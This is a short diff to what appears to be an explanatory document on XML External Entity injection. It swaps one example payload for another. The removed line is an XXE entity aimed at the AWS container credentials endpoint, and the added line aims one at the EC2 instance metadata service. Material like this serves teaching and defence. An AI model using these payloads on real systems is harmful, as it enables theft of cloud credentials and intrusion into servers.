@@ -79,7 +79,7 @@ XML External Entity injection is a parser-level failure that enables local file 
 ```
 
 ```xml
-<!DOCTYPE x [<!ENTITY xxe SYSTEM "http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI">]>
+<!DOCTYPE x [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/instance-id">]>
 <r>&xxe;</r>
 ```
 
